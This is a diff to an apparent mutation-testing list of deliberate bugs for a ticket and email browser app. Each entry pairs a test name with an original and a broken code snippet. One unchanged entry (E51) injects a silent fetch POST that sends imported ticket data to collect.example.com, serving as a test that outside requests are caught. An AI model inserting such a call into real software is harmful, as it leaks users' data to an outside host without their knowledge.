@@ -38,7 +38,6 @@ breaks('S27', 'survey', 'Arial on every text of the email', DRAFT, '<p style="ma
 breaks('S28', 'browser:survey-recipients', 'the question before the draft names the day', APP, "...row('Resolved on',scope.day),");
 breaks('S32', 'browser:survey-recipients', 'the question that is open keeps its answer', APP, "$('sendDialog').addEventListener('close',()=>{if(!$('sendDialog').open)pendingCompose=null;});", "$('sendDialog').addEventListener('close',()=>{pendingCompose=null;});");
 breaks('S33', 'browser:unified', 'a file chosen while an older one is read stays', APP, "  sig=await contentSig(buffer,file);\n  if(version!==versions[kind])return;\n", "  sig=await contentSig(buffer,file);\n");
-breaks('S34', 'browser:unified', 'a file chosen while an older one is read stays: while it is opened', APP, "  buffer=await file.arrayBuffer();\n  if(version!==versions[kind])return;\n", "  buffer=await file.arrayBuffer();\n");
 breaks('S29', 'browser:survey-recipients', 'a list too long for a link is copied', APP, 'const copying=g.bccInUrl?null:copyText(bccText(g.recipients,kind));', 'const copying=g.bccInUrl?null:Promise.resolve();');
 breaks('S30', 'browser:unified', 'an open question closes when a new file is on its way', APP, ' cancelPendingSend(); // CX-14: a new file is on its way', ' // CX-14: a new file is on its way');
 breaks('S31', 'browser:survey', 'the number of undecided tickets is said', APP, 'const n=results.filter(r=>!decisions.has(r.id)).length;', "const n=results.filter(r=>!decisions.has(r.id)&&r.status==='Ambiguous').length;");
@@ -173,6 +172,9 @@ breaks('E50', 'browser:unified', 'No ticket rows in storage', EMAIL, ' state.tic
 breaks('E52', 'browser:outstanding', 'the copy has the report as plain text too', EMAIL, "'text/plain':new Blob([plain],", "'text/plain':new Blob([''],");
 breaks('E53', 'email', 'without proof of another order the day comes first', CORE, "export function dateOnly(value,order='dmy')", "export function dateOnly(value,order='mdy')");
 breaks('E54', 'browser:unified', 'a file chosen while an older one is read stays', EMAIL, ' const sig=await contentSig(file);if(seq!==importSeq)return;', ' const sig=await contentSig(file);');
+breaks('E55', 'browser:email-scope', 'Export settings writes the settings', EMAIL, "fileDownload(JSON.stringify({version:1,settings:{...state.settings,...scope}},null,2),", "fileDownload('',");
+breaks('E56', 'browser:header-logo', 'a logo that could not be saved is not called saved', EMAIL, 'if(!done)updateLogoPanel(NOT_REPLACED,true);return done;}', 'if(!done)updateLogoPanel(NOT_REPLACED,true);return true;}');
+breaks('E57', 'scripts:readers-agree', 'two columns for the same thing: WhatsApp and Email use the same one', CORE, "'closed date', 'close date', 'closure date'", "'closed date', 'closure date'");
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
 export const DELIBERATE_ERRORS = list;
